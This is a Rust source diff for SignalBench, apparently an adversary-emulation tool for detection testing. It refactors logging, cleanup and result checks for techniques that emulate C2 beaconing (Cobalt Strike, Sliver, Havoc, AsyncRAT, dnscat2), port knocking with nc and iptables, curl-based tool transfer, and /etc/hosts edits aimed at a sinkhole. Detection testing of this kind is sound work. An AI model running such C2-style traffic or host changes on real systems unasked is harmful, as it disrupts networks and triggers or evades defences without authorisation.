-                if port.is_empty() {
-                    continue;
-                }
-
                 writeln!(
                     log_file_handle,
                     "### Knock {}/{} -> {}:{}",
@@ -1383,7 +1587,7 @@ impl AttackTechnique for TrafficSignaling {
 
                 if nc_available {
                     let nc_result = Command::new("nc")
-                        .args(["-z", "-w", "1", &knock_target, port])
+                        .args(["-z", "-w", "1", &knock_target, &port.to_string()])
                         .output()
                         .await;
                     match nc_result {
@@ -1417,12 +1621,13 @@ impl AttackTechnique for TrafficSignaling {
             info!("Outbound knock sequence sent to {knock_target} on ports {knock_ports}");
 
             // Build artifacts list with rule tracking data
-            let mut artifacts = vec![log_file.clone()];
+            let mut artifacts = run.finish();
             artifacts.push(format!("session_{id}"));
 
-            // Add each installed rule for cleanup tracking
-            for rule_spec in &installed_rules {
-                artifacts.push(format!("ipt_rule|{rule_spec}"));
+            // Every rule tried, for cleanup
+            for port in &attempted_rules {
+                let state = if installed_rules.contains(port) { "installed" } else { "attempted" };
+                artifacts.push(format!("ipt_rule|{port}|{state}"));
             }
 
             let success_count = installed_rules.len();
@@ -1474,7 +1679,7 @@ impl AttackTechnique for TrafficSignaling {
 
                         // Method 1: Delete by exact specification (most reliable)
                         let delete_cmd = format!(
-                            "iptables -D INPUT -p tcp --dport {port} --tcp-flags SYN SYN -j LOG --log-prefix 'PORT_KNOCK[{port}]: ' --log-level 4 2>/dev/null"
+                            "iptables -w 5 -D INPUT -p tcp --dport {port} --tcp-flags SYN SYN -j LOG --log-prefix 'PORT_KNOCK[{port}]: ' --log-level 4 2>/dev/null"
                         );
 
                         let delete_result = Command::new("bash")
@@ -1538,7 +1743,7 @@ impl AttackTechnique for TrafficSignaling {
 
                                         for line_num in line_numbers_to_delete {
                                             let delete_by_num_cmd =
-                                                format!("iptables -D INPUT {line_num}");
+                                                format!("iptables -w 5 -D INPUT {line_num}");
                                             let num_result = Command::new("bash")
                                                 .arg("-c")
                                                 .arg(&delete_by_num_cmd)
@@ -1576,16 +1781,18 @@ impl AttackTechnique for TrafficSignaling {
                         }
                     }
                 }
-
-                // Remove log files
-                if artifact.ends_with("port_knocking.log") && Path::new(artifact).exists() {
-                    if let Err(e) = fs::remove_file(artifact) {
-                        warn!("Failed to remove log file {artifact}: {e}");
-                    } else {
-                        info!("Removed log file: {artifact}");
-                    }
-                }
             }
+
+            // Then the run's log
+            let files: Vec<String> = artifacts
+                .iter()
+                .filter(|a| !a.starts_with("ipt_rule|") && !a.starts_with("session_"))
+                .cloned()
+                .collect();
+            let left = remove_artifacts(&files);
+            let installed = artifacts
+                .iter()
+                .any(|a| a.starts_with("ipt_rule|") && a.ends_with("|installed"));
 
             // Verify cleanup
             info!("Cleanup summary: {rules_removed} rules removed, {rules_failed} failed");
@@ -1596,6 +1803,12 @@ impl AttackTechnique for TrafficSignaling {
                 .output()
                 .await;
 
+            if installed && !verify_result.as_ref().is_ok_and(|o| o.status.success()) {
+                return Err(format!(
+                    "iptables INPUT could not be listed after the cleanup: PORT_KNOCK rules may remain \
+                     ({rules_removed} removed, {rules_failed} failed)"
+                ));
+            }
             if let Ok(output) = verify_result {
                 let rules = String::from_utf8_lossy(&output.stdout);
                 let remaining = rules
@@ -1606,15 +1819,32 @@ impl AttackTechnique for TrafficSignaling {
                 if remaining > 0 {
                     warn!("[WARN] Warning: {remaining} PORT_KNOCK rules still present in iptables");
                     warn!("Manual cleanup may be required: iptables -L INPUT -n --line-numbers | grep PORT_KNOCK");
+                    // Verified and still there: the cleanup failed (val110
+                    // G-1 audit), whatever the counts above say.
+                    return Err(format!(
+                        "{remaining} PORT_KNOCK rules still present in iptables INPUT \
+                         ({rules_removed} removed, {rules_failed} failed)"
+                    ));
                 } else {
                     info!("[OK] Cleanup verified: No PORT_KNOCK rules remain");
                 }
             }
 
-            Ok(())
+            left
         })
     }
 }
+/// T1105.001's result: a request counts when GitHub answered it (it said
+/// "Successfully attempted 5" with no curl on the host).
+fn github_outcome(answered: u32, total: u32, last_error: &str) -> (bool, String) {
+    let message = if answered >= total {
+        format!("Successfully attempted {total} suspicious GitHub downloads")
+    } else {
+        format!("{answered} of {total} suspicious GitHub downloads got an answer ({last_error})")
+    };
+    requests_outcome(answered, total, message)
+}
+
 pub struct SuspiciousGitHubToolTransfer {}
 
 #[async_trait]
@@ -1644,6 +1874,7 @@ impl AttackTechnique for SuspiciousGitHubToolTransfer {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -1657,11 +1888,8 @@ impl AttackTechnique for SuspiciousGitHubToolTransfer {
             .parse()
             .unwrap_or(5);
 
-        let log_file = config
-            .parameters
-            .get("log_file")
-            .unwrap_or(&"/tmp/signalbench_github_downloads.log".to_string())
-            .clone();
+        const DEFAULT_LOG: &str = "/tmp/signalbench_github_downloads.log";
+        let requested_log = param(config, "log_file");
 
         // Suspicious GitHub repository suffixes for simulation
         let suspicious_suffixes = vec![
@@ -1709,14 +1937,14 @@ impl AttackTechnique for SuspiciousGitHubToolTransfer {
                     technique_id: self.info().id,
                     success: true,
                     message: format!("DRY RUN: Would attempt {repo_count} GitHub downloads"),
-                    artifacts: vec![log_file],
+                    artifacts: vec![requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string())],
                     cleanup_required: false,
                 });
             }
 
             // Create the log file
-            let mut log =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {e}"))?;
+            let mut run = RunFiles::new();
+            let (_, mut log) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
 
             writeln!(log, "=== SignalBench Suspicious GitHub Tool Transfer ===")
                 .map_err(|e| format!("Failed to write to log file: {e}"))?;
@@ -1727,6 +1955,8 @@ impl AttackTechnique for SuspiciousGitHubToolTransfer {
             writeln!(log).map_err(|e| format!("Failed to write to log file: {e}"))?;
 
             // Attempt to curl each suspicious GitHub repo
+            let mut answered = 0u32;
+            let mut last_error = String::new();
             for (repo_name, repo_url) in &repo_list {
                 writeln!(log, "=== Attempting download: {repo_name} ===")
                     .map_err(|e| format!("Failed to write to log file: {e}"))?;
@@ -1743,6 +1973,12 @@ impl AttackTechnique for SuspiciousGitHubToolTransfer {
 
                 match output {
                     Ok(output) => {
+                        // 0 whatever the status: the repositories do not exist
+                        if output.status.success() {
+                            answered += 1;
+                        } else {
+                            last_error = format!("curl exit {}", output.status.code().unwrap_or(-1));
+                        }
                         writeln!(log, "Exit Code: {}", output.status.code().unwrap_or(-1))
                             .map_err(|e| format!("Failed to write to log file: {e}"))?;
                         writeln!(log, "Response:")
@@ -1759,6 +1995,7 @@ impl AttackTechnique for SuspiciousGitHubToolTransfer {
                     Err(e) => {
                         writeln!(log, "Error executing curl: {e}")
                             .map_err(|e| format!("Failed to write to log file: {e}"))?;
+                        last_error = format!("curl: {e}");
                     }
                 }
 
@@ -1767,11 +2004,12 @@ impl AttackTechnique for SuspiciousGitHubToolTransfer {
 
             info!("Completed {repo_count} suspicious GitHub download attempts");
 
+            let (success, message) = github_outcome(answered, repo_count as u32, &last_error);
             Ok(SimulationResult {
                 technique_id: self.info().id,
-                success: true,
-                message: format!("Successfully attempted {repo_count} suspicious GitHub downloads"),
-                artifacts: vec![log_file],
+                success,
+                message,
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -1779,15 +2017,7 @@ impl AttackTechnique for SuspiciousGitHubToolTransfer {
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("Removed artifact: {artifact}"),
-                        Err(e) => warn!("Failed to remove artifact {artifact}: {e}"),
-                    }
-                }
-            }
-            Ok(())
+            remove_artifacts(artifacts)
         })
     }
 }
@@ -1979,8 +2209,8 @@ impl AttackTechnique for SuspiciousDomainConnections {
                 profiles. Phase 2 simulates Stratum v1 cryptocurrency mining sessions \
                 (ports 3333/4444): subscribe, authorize, four rounds of mining.notify/ \
                 mining.submit, client.get_version, mining.ping/pong -- >= 5-second \
-                bidirectional dwell so PA-440 App-ID classifies each session as \
-                stratum-mining. Phase 3 sends an AsyncRAT TLS 1.2 handshake to \
+                bidirectional dwell, long enough for a firewall that identifies \
+                applications to classify each session as stratum-mining. Phase 3 sends an AsyncRAT TLS 1.2 handshake to \
                 sinkhole:8888 (CN=AsyncRAT Server). Phase 4 sends raw UDP/53 DNS probes: \
                 dnscat2 78-byte tunnel init packet, Cobalt Strike QTYPE A/TXT \
                 beacons (sids 45906/45907), and a T1048 high-volume exfil burst \
@@ -2013,16 +2243,14 @@ impl AttackTechnique for SuspiciousDomainConnections {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .cloned()
-                .unwrap_or_else(|| "/tmp/signalbench_suspicious_domains.log".to_string());
+            const DEFAULT_LOG: &str = "/tmp/signalbench_suspicious_domains.log";
+            let requested_log = param(config, "log_file");
 
             let timeout = config
                 .parameters
@@ -2031,7 +2259,6 @@ impl AttackTechnique for SuspiciousDomainConnections {
                 .unwrap_or(3);
 
             debug!("[T1071-IOC] Starting Suspicious Domain Connections technique");
-            debug!("[T1071-IOC] Log file: {}", log_file);
             debug!("[T1071-IOC] Timeout: {} seconds", timeout);
 
             // IOC domains based on ttp-bench and known threat patterns
@@ -2142,7 +2369,7 @@ impl AttackTechnique for SuspiciousDomainConnections {
                         C2_PROFILED_DOMAINS.len(),
                         STRATUM_MINING_DOMAINS.len()
                     ),
-                    artifacts: vec![log_file],
+                    artifacts: vec![requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string())],
                     cleanup_required: false,
                 });
             }
@@ -2150,14 +2377,14 @@ impl AttackTechnique for SuspiciousDomainConnections {
             // Check if running as root and handle /etc/hosts accordingly
             let running_as_root = is_running_as_root();
             let sinkhole_ip = resolve_sinkhole_ip().await;
-            let mut hosts_modified = false;
+            let mut hosts_block = HostsBlock::none();
 
             if running_as_root {
                 info!("[T1071-IOC] Running as root, adding safe test entries to /etc/hosts");
-                match add_hosts_entries(&sinkhole_ip) {
-                    Ok(added) => {
-                        hosts_modified = added;
-                        if added {
+                match HostsBlock::add(&sinkhole_ip) {
+                    Ok(block) => {
+                        hosts_block = block;
+                        if hosts_block.added {
                             println!("[OK] Added safe test entries to /etc/hosts");
                         } else {
                             println!("[OK] Safe test entries already present in /etc/hosts");
@@ -2173,8 +2400,8 @@ impl AttackTechnique for SuspiciousDomainConnections {
             }
 
             // Create log file
-            let mut log =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {}", e))?;
+            let mut run = RunFiles::new();
+            let (_, mut log) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
 
             writeln!(log, "# SignalBench Suspicious Domain Connections").unwrap();
             writeln!(
@@ -3870,8 +4097,8 @@ impl AttackTechnique for SuspiciousDomainConnections {
             // Initiates a TLS 1.2 handshake to sinkhole_ip:8888 via openssl s_client.
             // The sinkhole presents a self-signed certificate with CN=AsyncRAT Server.
             // TLS 1.2 is required: in TLS 1.3 the Certificate message is encrypted,
-            // making the CN= IOC invisible to PA-440 inline inspection without full
-            // SSL decryption.  -tls1_2 forces the older record format so the
+            // making the CN= IOC invisible to inline inspection without full TLS
+            // decryption.  -tls1_2 forces the older record format so the
             // Certificate appears in plaintext on the wire.
 
             println!("\n[T1071-IOC] Phase 3: AsyncRAT TLS Certificate Simulation");
@@ -4108,7 +4335,7 @@ impl AttackTechnique for SuspiciousDomainConnections {
             writeln!(log, "Phase 2 - Stratum connected: {}", stratum_connected).unwrap();
             writeln!(log, "Phase 3 - AsyncRAT TLS target: {}", asyncrat_addr).unwrap();
             writeln!(log, "Phase 4 - DNS probes sent: {}", dns_sent).unwrap();
-            if hosts_modified {
+            if hosts_block.added {
                 writeln!(log, "Hosts file modified: yes (cleanup required)").unwrap();
             }
 
@@ -4137,10 +4364,8 @@ impl AttackTechnique for SuspiciousDomainConnections {
             );
 
             // Build artifacts list, including hosts marker if modified
-            let mut artifacts = vec![log_file.clone()];
-            if hosts_modified {
-                artifacts.push(HOSTS_ARTIFACT_MARKER.to_string());
-            }
+            let mut artifacts = run.finish();
+            hosts_block.keep_for_cleanup(&mut artifacts);
 
             Ok(SimulationResult {
                 technique_id: self.info().id,
@@ -4165,41 +4390,7 @@ impl AttackTechnique for SuspiciousDomainConnections {
     }
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
-        Box::pin(async move {
-            debug!("[T1071-IOC] Starting cleanup");
-
-            // Check if we need to clean up /etc/hosts
-            if artifacts.contains(&HOSTS_ARTIFACT_MARKER.to_string()) {
-                if is_running_as_root() {
-                    match remove_hosts_entries() {
-                        Ok(()) => {
-                            info!("[T1071-IOC] Successfully cleaned up /etc/hosts entries");
-                        }
-                        Err(e) => {
-                            warn!("[T1071-IOC] Failed to clean up /etc/hosts: {}", e);
-                        }
-                    }
-                } else {
-                    warn!("[T1071-IOC] Cannot clean up /etc/hosts without root privileges");
-                    warn!("[T1071-IOC] Manually remove entries between {} and {}",
-                        HOSTS_MARKER_START, HOSTS_MARKER_END);
-                }
-            }
-
-            // Clean up log files and marker
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    if let Err(e) = fs::remove_file(artifact) {
-                        warn!("[T1071-IOC] Failed to remove {}: {}", artifact, e);
-                    } else {
-                        debug!("[T1071-IOC] Removed: {}", artifact);
-                    }
-                }
-            }
-
-            info!("[T1071-IOC] Cleanup complete");
-            Ok(())
-        })
+        Box::pin(async move { clean_up_domains("T1071-IOC", artifacts) })
     }
 }
 
@@ -4254,16 +4445,14 @@ impl AttackTechnique for SuspiciousDomainsHttp {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .cloned()
-                .unwrap_or_else(|| "/tmp/signalbench_t1071_http.log".to_string());
+            const DEFAULT_LOG: &str = "/tmp/signalbench_t1071_http.log";
+            let requested_log = param(config, "log_file");
             let timeout = config
                 .parameters
                 .get("timeout")
@@ -4316,21 +4505,21 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                         suspicious_domains.len(),
                         C2_PROFILED_DOMAINS.len()
                     ),
-                    artifacts: vec![log_file],
+                    artifacts: vec![requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string())],
                     cleanup_required: false,
                 });
             }
 
             let running_as_root = is_running_as_root();
             let sinkhole_ip = resolve_sinkhole_ip().await;
-            let mut hosts_modified = false;
+            let mut hosts_block = HostsBlock::none();
 
             if running_as_root {
                 info!("[T1071-IOC-HTTP] Running as root, adding safe test entries to /etc/hosts");
-                match add_hosts_entries(&sinkhole_ip) {
-                    Ok(added) => {
-                        hosts_modified = added;
-                        if added {
+                match HostsBlock::add(&sinkhole_ip) {
+                    Ok(block) => {
+                        hosts_block = block;
+                        if hosts_block.added {
                             println!("[OK] Added safe test entries to /etc/hosts");
                         } else {
                             println!("[OK] Safe test entries already present in /etc/hosts");
@@ -4343,8 +4532,8 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                 }
             }
 
-            let mut log = File::create(&log_file)
-                .map_err(|e| format!("Failed to create log file: {}", e))?;
+            let mut run = RunFiles::new();
+            let (_, mut log) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
             writeln!(log, "# SignalBench T1071-IOC-HTTP - HTTP C2 Framework Profiling").unwrap();
             writeln!(log, "# Timestamp: {}", chrono::Local::now()).unwrap();
             writeln!(log, "# Total domains: {}", suspicious_domains.len()).unwrap();
@@ -4371,6 +4560,11 @@ impl AttackTechnique for SuspiciousDomainsHttp {
             let dig_available = crate::utils::is_command_available("dig").await;
 
             for (domain, reason) in &suspicious_domains {
+                // A signal, or the hive's abort, ends the run here
+                if crate::runner::interrupt::interrupted() || run_record::told_to_stop() {
+                    writeln!(log, "{domain}: not tested (interrupted)").unwrap();
+                    continue;
+                }
                 let domain_is_safe = is_safe_domain(domain);
 
                 if !domain_is_safe && !running_as_root {
@@ -4473,7 +4667,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                             }
                             ws_args.push(ws_url);
                             writeln!(log, "Probe: {} {}", ws_method, ws_path).unwrap();
-                            match Command::new("curl").args(&ws_args).output().await {
+                            match sinkhole_curl().args(&ws_args).output().await {
                                 Ok(output) => {
                                     let result = String::from_utf8_lossy(&output.stdout);
                                     let ec = output.status.code().unwrap_or(-1);
@@ -4553,8 +4747,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                             if let Ok(mut tf) = tempfile::NamedTempFile::new() {
                                 if tf.write_all(&poshc2_body(variant_bytes)).is_ok() {
                                     let p = tf.path().to_string_lossy().to_string();
-                                    poshc2_args.push("-d".to_string());
-                                    poshc2_args.push(format!("@{}", p));
+                                    poshc2_args.extend(body_from_file(&p));
                                     poshc2_args.push(poshc2_url.clone());
                                     writeln!(
                                         log,
@@ -4562,7 +4755,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                         vi + 1
                                     )
                                     .unwrap();
-                                    match Command::new("curl")
+                                    match sinkhole_curl()
                                         .args(&poshc2_args)
                                         .output()
                                         .await
@@ -4719,7 +4912,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                 );
                             }
                         }
-                        sleep(Duration::from_secs(2)).await;
+                        crate::runner::interrupt::sleep_unless_interrupted(Duration::from_secs(2)).await;
                     } else if profile.domain == "signalbench-rat.xyz" {
                         println!(
                             "[T1071-IOC-HTTP]   Framework: {} (19-request Sliver session)",
@@ -4816,7 +5009,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                 ri + 1, sliver_total, sid, method, path
                             )
                             .unwrap();
-                            match Command::new("curl").args(&sl_args).output().await {
+                            match sinkhole_curl().args(&sl_args).output().await {
                                 Ok(output) => {
                                     let res =
                                         String::from_utf8_lossy(&output.stdout);
@@ -4874,7 +5067,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                 sliver_total
                             );
                         }
-                        sleep(Duration::from_secs(2)).await;
+                        crate::runner::interrupt::sleep_unless_interrupted(Duration::from_secs(2)).await;
                     } else if profile.domain == "signalbench-malware.ru" {
                         println!(
                             "[T1071-IOC-HTTP]   Framework: {} (6-pattern CS sequence)",
@@ -4899,7 +5092,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                     $args.join(" ")
                                 )
                                 .unwrap();
-                                match Command::new("curl").args(&$args).output().await {
+                                match sinkhole_curl().args(&$args).output().await {
                                     Ok(output) => {
                                         let res =
                                             String::from_utf8_lossy(&output.stdout);
@@ -4999,7 +5192,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                         "-H".to_string(),
                                         "Content-Type: application/octet-stream"
                                             .to_string(),
-                                        "-d".to_string(), format!("@{}", p),
+                                        "--data-binary".to_string(), format!("@{}", p),
                                         format!("{}/submit.php?id=1", cs_base),
                                     ];
                                     Some((args, tf))
@@ -5051,7 +5244,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                         "-A".to_string(),
                                         profile.user_agent.to_string(),
                                         "-H".to_string(), cs_host.clone(),
-                                        "-d".to_string(), format!("@{}", p),
+                                        "--data-binary".to_string(), format!("@{}", p),
                                         format!(
                                             "{}/compatible?id={}",
                                             cs_base, cs_uuid
@@ -5090,7 +5283,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                         "-H".to_string(), cs_host.clone(),
                                         "-H".to_string(),
                                         "Content-Type: application/json".to_string(),
-                                        "-d".to_string(), format!("@{}", p),
+                                        "--data-binary".to_string(), format!("@{}", p),
                                         format!("{}/track", cs_base),
                                     ];
                                     Some((args, tf))
@@ -5114,7 +5307,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                 "  [--] Cobalt Strike 6-pattern sequence failed"
                             );
                         }
-                        sleep(Duration::from_secs(2)).await;
+                        crate::runner::interrupt::sleep_unless_interrupted(Duration::from_secs(2)).await;
                     } else if profile.domain == "signalbench-havoc.cc" {
                         println!(
                             "[T1071-IOC-HTTP]   Framework: {} (3-request Havoc sequence)",
@@ -5147,7 +5340,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                             ),
                         ];
                         writeln!(log, "Havoc req 1/3: GET /js/jquery").unwrap();
-                        match Command::new("curl").args(&hav1_args).output().await {
+                        match sinkhole_curl().args(&hav1_args).output().await {
                             Ok(output) => {
                                 let ec = output.status.code().unwrap_or(-1);
                                 if is_fallback {
@@ -5199,7 +5392,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                     "-H".to_string(), havoc_host.clone(),
                                     "-H".to_string(),
                                     "Content-Type: application/octet-stream".to_string(),
-                                    "-d".to_string(), format!("@{}", p),
+                                    "--data-binary".to_string(), format!("@{}", p),
                                     format!(
                                         "{}/Collectors/3.0/settings/mail/",
                                         havoc_base
@@ -5210,7 +5403,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                     "Havoc req 2/3: POST /Collectors/ (DEADBEEF)"
                                 )
                                 .unwrap();
-                                match Command::new("curl")
+                                match sinkhole_curl()
                                     .args(&hav2_args)
                                     .output()
                                     .await
@@ -5262,7 +5455,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                     "-H".to_string(), havoc_host.clone(),
                                     "-H".to_string(),
                                     "Content-Type: application/octet-stream".to_string(),
-                                    "-d".to_string(), format!("@{}", p),
+                                    "--data-binary".to_string(), format!("@{}", p),
                                     format!(
                                         "{}/Collectors/3.0/events/mail/",
                                         havoc_base
@@ -5273,7 +5466,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                     "Havoc req 3/3: POST /Collectors/ (B16B00B5)"
                                 )
                                 .unwrap();
-                                match Command::new("curl")
+                                match sinkhole_curl()
                                     .args(&hav3_args)
                                     .output()
                                     .await
@@ -5318,7 +5511,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                         } else {
                             println!("  [--] Havoc 3-request sequence failed");
                         }
-                        sleep(Duration::from_secs(2)).await;
+                        crate::runner::interrupt::sleep_unless_interrupted(Duration::from_secs(2)).await;
                     } else {
                         // Standard C2 framework profile (AdaptixC2, Empire, Mythic, etc.)
                         println!(
@@ -5362,9 +5555,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                     if tf.write_all(body_bytes).is_ok() {
                                         let path =
                                             tf.path().to_string_lossy().to_string();
-                                        primary_args.push("-d".to_string());
-                                        primary_args
-                                            .push(format!("@{}", path));
+                                        primary_args.extend(body_from_file(&path));
                                         primary_body_tf = Some(tf);
                                     } else {
                                         primary_body_tf = None;
@@ -5384,7 +5575,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                             primary_args.join(" ")
                         )
                         .unwrap();
-                        match Command::new("curl").args(&primary_args).output().await {
+                        match sinkhole_curl().args(&primary_args).output().await {
                             Ok(output) => {
                                 let result =
                                     String::from_utf8_lossy(&output.stdout);
@@ -5458,9 +5649,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                         if tf.write_all(body_bytes).is_ok() {
                                             let path =
                                                 tf.path().to_string_lossy().to_string();
-                                            followup_args.push("-d".to_string());
-                                            followup_args
-                                                .push(format!("@{}", path));
+                                            followup_args.extend(body_from_file(&path));
                                             followup_body_tf = Some(tf);
                                         } else {
                                             followup_body_tf = None;
@@ -5480,7 +5669,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                                 followup_args.join(" ")
                             )
                             .unwrap();
-                            match Command::new("curl")
+                            match sinkhole_curl()
                                 .args(&followup_args)
                                 .output()
                                 .await
@@ -5523,14 +5712,8 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                     }
                 } else {
                     // Plain curl for DGA, IP, Tor-proxy, mining-pool domains without profile
-                    let curl_result = Command::new("curl")
-                        .args([
-                            "-s", "-o", "/dev/null",
-                            "-w", "%{http_code},%{time_total},%{remote_ip}",
-                            "--max-time", &timeout.to_string(),
-                            "--connect-timeout", &timeout.to_string(),
-                            &format!("http://{}", domain),
-                        ])
+                    let curl_result = sinkhole_curl()
+                        .args(plain_curl_args(domain, &sinkhole_ip, timeout))
                         .output()
                         .await;
                     match curl_result {
@@ -5576,7 +5759,11 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                         }
                     }
                 } else {
-                    match tokio::net::lookup_host(format!("{domain}:0")).await {
+                    // (bounded: two dead name servers take 20 s a name)
+                    match async_timeout(Duration::from_secs(5), tokio::net::lookup_host(format!("{domain}:0")))
+                        .await
+                        .unwrap_or_else(|_| Err(std::io::Error::other("no answer within 5 s")))
+                    {
                         Ok(addrs) => {
                             let ips: Vec<String> =
                                 addrs.map(|a| a.ip().to_string()).collect();
@@ -5624,14 +5811,14 @@ impl AttackTechnique for SuspiciousDomainsHttp {
                 connection_count, successful_connections, skipped_count
             );
 
-            let mut artifacts = vec![log_file.clone()];
-            if hosts_modified {
-                artifacts.push(HOSTS_ARTIFACT_MARKER.to_string());
-            }
+            let mut artifacts = run.finish();
+            hosts_block.keep_for_cleanup(&mut artifacts);
 
             Ok(SimulationResult {
                 technique_id: "T1071-IOC-HTTP".to_string(),
-                success: true,
+                // Sent without an answer to wait for (is_fallback), or cut
+                // off before the first: neither is a failure to connect.
+                success: successful_connections > 0 || connection_count == 0 || is_fallback,
                 message: format!(
                     "HTTP C2 framework profiling: {} domain connections ({} ok, {} failed, {} skipped)",
                     connection_count,
@@ -5646,46 +5833,7 @@ impl AttackTechnique for SuspiciousDomainsHttp {
     }
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
-        Box::pin(async move {
-            debug!("[T1071-IOC-HTTP] Starting cleanup");
-            if artifacts.contains(&HOSTS_ARTIFACT_MARKER.to_string()) {
-                if is_running_as_root() {
-                    match remove_hosts_entries() {
-                        Ok(()) => {
-                            info!("[T1071-IOC-HTTP] Cleaned up /etc/hosts entries");
-                        }
-                        Err(e) => {
-                            warn!(
-                                "[T1071-IOC-HTTP] Failed to clean up /etc/hosts: {}",
-                                e
-                            );
-                        }
-                    }
-                } else {
-                    warn!(
-                        "[T1071-IOC-HTTP] Cannot clean up /etc/hosts without root privileges"
-                    );
-                    warn!(
-                        "[T1071-IOC-HTTP] Manually remove entries between {} and {}",
-                        HOSTS_MARKER_START, HOSTS_MARKER_END
-                    );
-                }
-            }
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    if let Err(e) = fs::remove_file(artifact) {
-                        warn!(
-                            "[T1071-IOC-HTTP] Failed to remove {}: {}",
-                            artifact, e
-                        );
-                    } else {
-                        debug!("[T1071-IOC-HTTP] Removed: {}", artifact);
-                    }
-                }
-            }
-            info!("[T1071-IOC-HTTP] Cleanup complete");
-            Ok(())
-        })
+        Box::pin(async move { clean_up_domains("T1071-IOC-HTTP", artifacts) })
     }
 }
 
@@ -5703,8 +5851,8 @@ impl AttackTechnique for SuspiciousDomainsStratum {
                 mining.subscribe -> set_difficulty + mining.notify -> mining.authorize -> \
                 set_difficulty + mining.notify + client.get_version -> 4x mining.submit + \
                 mining.notify (1s inter-round sleep) -> mining.ping/pong -> top-up sleep to reach \
-                >=5s total dwell. The >=5s bidirectional session causes Palo Alto PA-440 App-ID \
-                to classify traffic as stratum-mining."
+                >=5s total dwell, long enough for a firewall that identifies applications to \
+                classify the traffic as stratum-mining."
                 .to_string(),
             category: "COMMAND_AND_CONTROL".to_string(),
             parameters: vec![TechniqueParameter {
@@ -5721,16 +5869,14 @@ impl AttackTechnique for SuspiciousDomainsStratum {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .cloned()
-                .unwrap_or_else(|| "/tmp/signalbench_t1071_stratum.log".to_string());
+            const DEFAULT_LOG: &str = "/tmp/signalbench_t1071_stratum.log";
+            let requested_log = param(config, "log_file");
 
             if dry_run {
                 info!(
@@ -5754,20 +5900,20 @@ impl AttackTechnique for SuspiciousDomainsStratum {
                         STRATUM_MINING_DOMAINS.len(),
                         STRATUM_PORTS.len()
                     ),
-                    artifacts: vec![log_file],
+                    artifacts: vec![requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string())],
                     cleanup_required: false,
                 });
             }
 
             let running_as_root = is_running_as_root();
             let sinkhole_ip = resolve_sinkhole_ip().await;
-            let mut hosts_modified = false;
+            let mut hosts_block = HostsBlock::none();
 
             if running_as_root {
-                match add_hosts_entries(&sinkhole_ip) {
-                    Ok(added) => {
-                        hosts_modified = added;
-                        if added {
+                match HostsBlock::add(&sinkhole_ip) {
+                    Ok(block) => {
+                        hosts_block = block;
+                        if hosts_block.added {
                             println!("[OK] Added safe test entries to /etc/hosts");
                         }
                     }
@@ -5780,8 +5926,8 @@ impl AttackTechnique for SuspiciousDomainsStratum {
                 }
             }
 
-            let mut log = File::create(&log_file)
-                .map_err(|e| format!("Failed to create log file: {}", e))?;
+            let mut run = RunFiles::new();
+            let (_, mut log) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
             writeln!(
                 log,
                 "# SignalBench T1071-IOC-STRATUM - Stratum Mining Protocol Simulation"
